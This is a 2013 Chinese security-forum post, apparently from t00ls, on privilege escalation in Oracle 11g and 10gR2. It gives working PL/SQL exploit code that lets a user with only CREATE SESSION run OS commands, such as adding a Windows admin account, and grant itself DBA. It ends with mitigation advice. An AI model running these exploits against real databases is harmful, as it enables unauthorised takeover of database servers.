@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>渗透oracle11g</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>渗透oracle11g</h1>
+
+<div class="meta">
+
+作者：winxwin
+
+<br>
+
+发布时间：2013-07-20 12:32:23
+
+<br>
+
+浏览：20563
+
+&nbsp;&nbsp;
+
+评论：55
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">渗透oracle11g</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-20 12:32:23</span>
+<span class="meta_comments"><a href="articles-23608.html#comments">55</a></span>
+                        <span class="meta_author"><a href="members-profile-5944.html" title="winxwin" rel="author" class="article-meta-data"><i class="fa fa-user"></i>winxwin</a></span>
+                        <span class="meta_eyes">20563</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">我曾经在90sec论坛里发过这两篇文章，目测t00ls里关于oracle攻防方面的文档很少，算是科普一下，再次拿出来分享，也给自己攒点积分好能看别人发的帖子<img src="images/smilies/default/bq74.gif" smilieid="446" border="0" alt=""> <br>
+<br>
+<strong><font size="4">一.&nbsp;&nbsp;漏洞概要</font></strong><br>
+漏洞描述： <br>
+Oracle11g自身权限配置的缺陷，导致只拥有CREATE SESSION权限的用户能够完全控制整个系统。<br>
+受影响版本：<br>
+Oracle Database 11.1.0.7.0以及更低版本<br>
+<br>
+<strong><font size="4">二.&nbsp;&nbsp;原理分析</font></strong><br>
+<strong>2.1&nbsp;&nbsp;获取Java执行权限</strong><br>
+在oracle当中，可以利用java访问系统文件、执行命令以及创建socket。而java权限的信息被保存在JAVA$POLICY$表中，如图所示<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011016a27dccd436e4a4c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011016a27dccd436e4a4c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+JAVA$POLICY$表下有一个视图DBA_JAVA_POLICY，实际上所有用户的java权限都在此视图当中。<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011013b136def31c42ead.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011013b136def31c42ead.jpg" class="size-full visible animated" width="480px"></a></div><br>
+要利用java去干我们想要做的事情，首先需要获取java权限。默认PUBLIC账户仅拥有CREATE SESSION的权限。但是ORACLE在Java权限处理上存在一个缺陷，默认Oracle下有一个DBMS_JVM_EXP_PERMS包，利用它我们可以获得对任意文件执行java的权限。DBMS_JVM_EXP_PERMS包其实是用来在不同的Oracle数据库服务器之间导入导出java权限为的是方便部署以及升级java应用程序。<br>
+默认DBMS_JVM_EXP_PERMS包的属主是SYS，但是它对PUBLIC有执行权限。DBMS_JVM_EXP_PERMS包含一个存储过程IMPORT_JVM_PERMS，利用此存储过程我们可以将自定义的policy添加到JAVA$POLICY$表当中，比如我们自定义策略SELECT 'GRANT','GENXOR','SYS','java.io.FilePermission','&lt;&lt;ALL FILES&gt;&gt;','execute','ENABLED' FROM DUAL，然后执行IMPORT_JVM_PERMS将自定义策略添加到JAVA$POLICY$中，这样账户GENXOR便拥有了所有文件的java执行权限，这样随便找一个带有Runtime.getRuntime().exec()的class便能够执行任意系统命令了，这一点后面详细说明。例如：<div id="code0"><pre><code>DECLARE<br>
+POL DBMS_JVM_EXP_PERMS.TEMP_JAVA_POLICY;<br>
+CURSOR C1 IS SELECT <br>
+'GRANT','GENXOR','SYS','java.io.FilePermission',<br>
+'&lt;&lt;ALL FILES&gt;&gt;','execute','ENABLED' FROM DUAL;<br>
+BEGIN<br>
+OPEN C1;<br>
+FETCH C1 BULK COLLECT INTO POL;<br>
+CLOSE C1;<br>
+DBMS_JVM_EXP_PERMS.IMPORT_JVM_PERMS(POL);<br>
+END;<br>
+/</code></pre></div>如果我们创建的oracle用户有CREATE PROCEDURE权限，便可以创建java class源以及PL/SQL包程序执行任意系统命令，但是现实总是残酷的，我们没有CREATE PROCEDURE权限。因为无法自定义java源，所以只能去寻找oracle中现存的class文件，通过反复查找发现在oracle/aurora/util中存在一个Wrapper.class文件，分析其代码发现存在Runtime.getRuntime().exec()，如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/130720110110a40a0c24c427d2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/130720110110a40a0c24c427d2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+Oracle对PUBLIC还真是仁慈，在ORACLE中还存在一个DBMS_JAVA包，属主也是SYS，而且默认也PUBLIC有执行权限。这里调用DBMS_JAVA.RUNJAVA函数并配合上面获得的任意文件执行java的权限执行Wrapper.class，便可以完美执行系统命令。例如：<br>
+SELECT DBMS_JAVA.RUNJAVA('oracle/aurora/util/Wrapper c:\\windows\\system32\\cmd.exe /c net user admin password /add') FROM DUAL;<br>
+<br>
+<strong>2.2&nbsp;&nbsp;获取DBA权限</strong><br>
+在DBMS_JAVA包中有一个SET_OUTPUT_TO_JAVA函数，描述如下所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011011a003fd1419fa552.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011011a003fd1419fa552.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这里我们关心的是最后面的INITIALIZATION_STATEMENT和FINALIZATION_STATEMENT这两个参数，这里可以将我们的要执行的sql语句插入到这两个参数当中。此函数允许用户将System.out和System.err的java输出从定向到一个新的session，当session创建时我们的sql代码也就执行了。如果我们能找到一个SYS权限的包并将输出写入到System.out和System.err中，这样新创建的session便是sys权限的，我们插入的sql代码也是以SYS权限执行的。<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 很幸运，在Oracle确实存在这样的package，DBMS_CDC_ISUBSCRIBE是一个属主为SYS，并且PUBLIC可以执行的包程序，此package包含一个存储过程INT_PURGE_WINDOW，如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/130720110158fb53ce3637f6c3.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/130720110158fb53ce3637f6c3.jpg" class="size-full visible animated" width="372px"></a></div><br>
+可以看到INT_PURGE_WINDOW有两个参数，SUBSCRIPTION_NAME和SUBSCRIPTION_NAME，这里我们传入一个无效的SUBSCRIPTION_NAME强制产生错误并写入到System.err，此时会创建一个新的session并且是SYS权限，与此同时我们插入的SQL代码也以SYS权限执行了。例如：<div id="code1"><pre><code>SELECT DBMS_JAVA.SET_OUTPUT_TO_JAVA('ID','oracle/aurora/rdbms/DbmsJava','SYS','writeOutputToFile','TEXT', NULL, NULL, NULL, NULL,0,1,1,1,1,0,'DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN EXECUTE IMMEDIATE ''GRANT DBA TO GENXOR''; END;', 'BEGIN NULL; END;') FROM DUAL;<br>
+/<br>
+EXEC DBMS_CDC_ISUBSCRIBE.INT_PURGE_WINDOW('NO_SUCH_SUBSCRIPTION',SYSDATE());</code></pre></div><strong><font size="4">三.&nbsp;&nbsp;技术验证</font></strong><br>
+<strong>3.1&nbsp;&nbsp;获取Java执行权限</strong><br>
+先给出POC：<div id="code2"><pre><code>DECLARE<br>
+POL DBMS_JVM_EXP_PERMS.TEMP_JAVA_POLICY;<br>
+CURSOR C1 IS SELECT <br>
+'GRANT','GENXOR','SYS','java.io.FilePermission',<br>
+'&lt;&lt;ALL FILES&gt;&gt;','execute','ENABLED' FROM DUAL;<br>
+BEGIN<br>
+OPEN C1;<br>
+FETCH C1 BULK COLLECT INTO POL;<br>
+CLOSE C1;<br>
+DBMS_JVM_EXP_PERMS.IMPORT_JVM_PERMS(POL);<br>
+END;<br>
+/<br>
+SELECT DBMS_JAVA.RUNJAVA('oracle/aurora/util/Wrapper c:\\windows\\system32\\cmd.exe /c net user admin password /add') FROM DUAL;</code></pre></div>这里在Windows Server 2003上安装Oracle 11.1.0.6.0，然后创建一个genxor用户并只授予CREATE SESSION权限，<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201101950d995ff413a677.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201101950d995ff413a677.jpg" class="size-full visible animated" width="480px"></a></div><br>
+下面执行脚本，如图所示<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201101fdb604b7d55ffad2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201101fdb604b7d55ffad2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这里去JAVA$POLICY$表当中看一下，已经给GENXOR用户授予权限，<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011013a3d8e3ef7a69de0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011013a3d8e3ef7a69de0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+同时admin账户也添加成功，如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201101aca80238071d2ef2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201101aca80238071d2ef2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+此处可以用DBMS_JAVA_TEST.FUNCALL替换DBMS_JAVA.RUNJAVA执行，代码如下：<br>
+SELECT DBMS_JAVA.RUNJAVA('oracle/aurora/util/Wrapper c:\\windows\\system32\\cmd.exe /c net user admin /add') FROM DUAL;<br>
+<br>
+在Oracle 10gR2当中，DBMS_JVM_EXP_PERMS包也存在此缺陷，利用方法大同小异。不同的是要执行java文件还需要拥有writeFileDescriptor和readFileDescriptor的权限，并且在Oracle 10gR2的DBMS_JAVA包中没有RUNJAVA函数，这里只能调用DBMS_JAVA_TEST.FUNCALL函数。PoC如下：<div id="code3"><pre><code>DECLARE<br>
+POL DBMS_JVM_EXP_PERMS.TEMP_JAVA_POLICY;<br>
+CURSOR C1 IS SELECT 'GRANT',USER(),'SYS','java.io.FilePermission','&lt;&lt;ALL FILES&gt;&gt;','execute','ENABLED' FROM DUAL;<br>
+BEGIN<br>
+OPEN C1;<br>
+FETCH C1 BULK COLLECT INTO POL;<br>
+CLOSE C1;<br>
+DBMS_JVM_EXP_PERMS.IMPORT_JVM_PERMS(POL);<br>
+END;<br>
+/<br>
+DECLARE<br>
+POL DBMS_JVM_EXP_PERMS.TEMP_JAVA_POLICY;<br>
+CURSOR C1 IS SELECT 'GRANT',USER(),'SYS','java.lang.RuntimePermission','writeFileDescriptor',NULL,'ENABLED' FROM DUAL;<br>
+BEGIN<br>
+OPEN C1;<br>
+FETCH C1 BULK COLLECT INTO POL;<br>
+CLOSE C1;<br>
+DBMS_JVM_EXP_PERMS.IMPORT_JVM_PERMS(POL);<br>
+END;<br>
+/<br>
+DECLARE<br>
+POL DBMS_JVM_EXP_PERMS.TEMP_JAVA_POLICY;<br>
+CURSOR C1 IS SELECT 'GRANT',USER(),'SYS','java.lang.RuntimePermission','readFileDescriptor',NULL,'ENABLED' FROM DUAL;<br>
+BEGIN<br>
+OPEN C1;<br>
+FETCH C1 BULK COLLECT INTO POL;<br>
+CLOSE C1;<br>
+DBMS_JVM_EXP_PERMS.IMPORT_JVM_PERMS(POL);<br>
+END;<br>
+/<br>
+SELECT DBMS_JAVA_TEST.FUNCALL('oracle/aurora/util/Wrapper','main','/bin/bash','-c','/sbin/ifconfig&gt;/tmp/a.txt') FROM DUAL;</code></pre></div>执行结果如下所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201101f3ddb1e2b696b5bf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201101f3ddb1e2b696b5bf.jpg" class="size-full visible animated" width="480px"></a></div><br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201102422c08ff45cca248.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201102422c08ff45cca248.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>3.2&nbsp;&nbsp;获取DBA</strong><br>
+先给出POC：<div id="code4"><pre><code>SELECT DBMS_JAVA.SET_OUTPUT_TO_JAVA('ID','oracle/aurora/rdbms/DbmsJava','SYS','writeOutputToFile','TEXT', NULL, NULL, NULL, NULL,0,1,1,1,1,0,'DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN EXECUTE IMMEDIATE ''GRANT DBA TO GENXOR''; END;', 'BEGIN NULL; END;') FROM DUAL;<br>
+/<br>
+EXEC DBMS_CDC_ISUBSCRIBE.INT_PURGE_WINDOW('NO_SUCH_SUBSCRIPTION',SYSDATE());</code></pre></div>执行结果如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011023697c95d90bcea31.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011023697c95d90bcea31.jpg" class="size-full visible animated" width="480px"></a></div> <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011025d5078344615bed4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011025d5078344615bed4.jpg" class="size-full visible animated" width="480px"></a></div> <br>
+下面可以进一步授予javasyspriv角色，创建java源，存储过程……….<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072011028932cfa71bf615d2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072011028932cfa71bf615d2.jpg" class="size-full visible animated" width="480px"></a></div> <br>
+<br>
+<strong><font size="4">四.&nbsp;&nbsp;总结</font></strong><br>
+<strong>4.1&nbsp;&nbsp;漏洞小结</strong><br>
+问题的根源在于ORACLE默认把DBMS_JVM_EXP_PERMS、DBMS_JAVA以及DBMS_JAVA_TEST等危险package的执行权限直接授予了PUBLIC，导致只要拥有CREATE SESSION权限，便能执行java程序，进而控制整个系统。<br>
+<strong>4.2&nbsp;&nbsp;防护方案</strong><br>
+0x01、如果不需要用java，可以将JVM从oracle中移除。要删除java可以执行%ORACLE_HOME%\javavm\install目录中的rmjvm.sql脚本。<br>
+0x02、回收PUBLIC用户的DBMS_JVM_EXP_PERMS、DBMS_JAVA以及DBMS_JAVA_TEST执行权限。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/44_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5944.html"><span>winxwin</span></a><span class="posts">8篇文章</span><span class="posts">38篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
